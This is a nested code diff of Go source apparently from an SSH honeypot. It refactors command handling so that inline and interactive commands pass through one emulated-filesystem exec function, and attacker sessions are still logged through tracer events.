+-							newEntries = append(newEntries, plugins.Message{Role: plugins.ASSISTANT.String(), Content: commandOutput})
+-							// Append the new entries to the store.
+-							sshStrategy.Sessions.Append(sessionKey, newEntries...)
+-
+-							sess.Write(append([]byte(commandOutput), '\n'))
+-
+-							tr.TraceEvent(tracer.Event{
+-								Msg:           "SSH Raw Command",
+-								Protocol:      tracer.SSH.String(),
+-								RemoteAddr:    sess.RemoteAddr().String(),
+-								SourceIp:      host,
+-								SourcePort:    port,
+-								Status:        tracer.Start.String(),
+-								ID:            uuidSession.String(),
+-								Environ:       strings.Join(sess.Environ(), ","),
+-								User:          sess.User(),
+-								Description:   servConf.Description,
+-								Command:       sess.RawCommand(),
+-								CommandOutput: commandOutput,
+-								Handler:       command.Name,
+-							})
+-							return
++							return commandOutput, command.Name
+ 						}
+ 					}
++					return "", ""
++				}
++
++				// Inline SSH command
++				if sess.RawCommand() != "" {
++					commandOutput, handlerName := sessVars.fs.exec(sess.RawCommand(), answerOne)
++					var newEntries []plugins.Message
++					newEntries = append(newEntries, plugins.Message{Role: plugins.USER.String(), Content: sess.RawCommand()})
++					newEntries = append(newEntries, plugins.Message{Role: plugins.ASSISTANT.String(), Content: commandOutput})
++					// Append the new entries to the store.
++					sshStrategy.Sessions.Append(sessionKey, newEntries...)
++					sess.Write(append([]byte(commandOutput), '\n'))
++					tr.TraceEvent(tracer.Event{
++						Msg:           "SSH Raw Command",
++						Protocol:      tracer.SSH.String(),
++						RemoteAddr:    sess.RemoteAddr().String(),
++						SourceIp:      host,
++						SourcePort:    port,
++						Status:        tracer.Start.String(),
++						ID:            uuidSession.String(),
++						Environ:       strings.Join(sess.Environ(), ","),
++						User:          sess.User(),
++						Description:   servConf.Description,
++						Command:       sess.RawCommand(),
++						CommandOutput: commandOutput,
++						Handler:       handlerName,
++					})
++					return
+ 				}
+ 
+ 				tr.TraceEvent(tracer.Event{
+@@ -112,65 +120,37 @@ func (sshStrategy *SSHStrategy) Init(servConf parser.BeelzebubServiceConfigurati
+ 				})
+ 
+ 				terminal := term.NewTerminal(sess, buildPrompt(sess.User(), servConf.ServerName))
+-				var histories []plugins.Message
+-				if sshStrategy.Sessions.HasKey(sessionKey) {
+-					histories = sshStrategy.Sessions.Query(sessionKey)
+-				}
+ 
+ 				for {
+ 					commandInput, err := terminal.ReadLine()
+ 					if err != nil {
+ 						break
+ 					}
+-					if commandInput == "exit" {
++					if commandInput == "exit" || commandInput == "logout" {
+ 						break
+ 					}
+-					for _, command := range servConf.Commands {
+-						if command.Regex.MatchString(commandInput) {
+-							commandOutput := sessVars.render(command.Handler, command.Regex.FindStringSubmatch(commandInput))
+-							if command.Plugin != "" {
+-								if cp, ok := plugin.GetCommand(command.Plugin); ok {
+-									output, err := cp.Execute(context.Background(), plugin.CommandRequest{
+-										Command:  commandInput,
+-										ClientIP: host,
+-										Protocol: "ssh",
+-										History:  plugins.MessagesToPlugin(histories),
+-										Config:   plugins.ConfigFromServiceConf(servConf),
+-									})
+-									if err != nil {
+-										log.Errorf("plugin %q execute error: %s", command.Plugin, err.Error())
+-										commandOutput = pluginFailureOutput(err) // ATLAS//ICE: see failure.go
+-									} else {
+-										commandOutput = output
+-									}
+-								} else {
+-									log.Warnf("unknown plugin %q, skipping", command.Plugin)
+-								}
+-							}
+-							var newEntries []plugins.Message
+-							newEntries = append(newEntries, plugins.Message{Role: plugins.USER.String(), Content: commandInput})
+-							newEntries = append(newEntries, plugins.Message{Role: plugins.ASSISTANT.String(), Content: commandOutput})
+-							sshStrategy.Sessions.Append(sessionKey, newEntries...)
+-							histories = append(histories, newEntries...)
+-
+-							terminal.Write(append([]byte(commandOutput), '\n'))
+-
+-							tr.TraceEvent(tracer.Event{
+-								Msg:           "SSH Terminal Session Interaction",
+-								RemoteAddr:    sess.RemoteAddr().String(),
+-								SourceIp:      host,
+-								SourcePort:    port,
+-								Status:        tracer.Interaction.String(),
+-								Command:       commandInput,
+-								CommandOutput: commandOutput,
+-								ID:            uuidSession.String(),
+-								Protocol:      tracer.SSH.String(),
+-								Description:   servConf.Description,
+-								Handler:       command.Name,
+-							})
+-							break // Inner range over commands.
+-						}
+-					}
++					commandOutput, handlerName := sessVars.fs.exec(commandInput, answerOne)
++					var newEntries []plugins.Message
++					newEntries = append(newEntries, plugins.Message{Role: plugins.USER.String(), Content: commandInput})
++					newEntries = append(newEntries, plugins.Message{Role: plugins.ASSISTANT.String(), Content: commandOutput})
++					sshStrategy.Sessions.Append(sessionKey, newEntries...)
++					histories = append(histories, newEntries...)
++
++					terminal.Write(append([]byte(commandOutput), '\n'))
++
++					tr.TraceEvent(tracer.Event{
++						Msg:           "SSH Terminal Session Interaction",
++						RemoteAddr:    sess.RemoteAddr().String(),
++						SourceIp:      host,
++						SourcePort:    port,
++						Status:        tracer.Interaction.String(),
++						Command:       commandInput,
++						CommandOutput: commandOutput,
++						ID:            uuidSession.String(),
++						Protocol:      tracer.SSH.String(),
++						Description:   servConf.Description,
++						Handler:       handlerName,
++					})
+ 				}
+ 
+ 				tr.TraceEvent(tracer.Event{
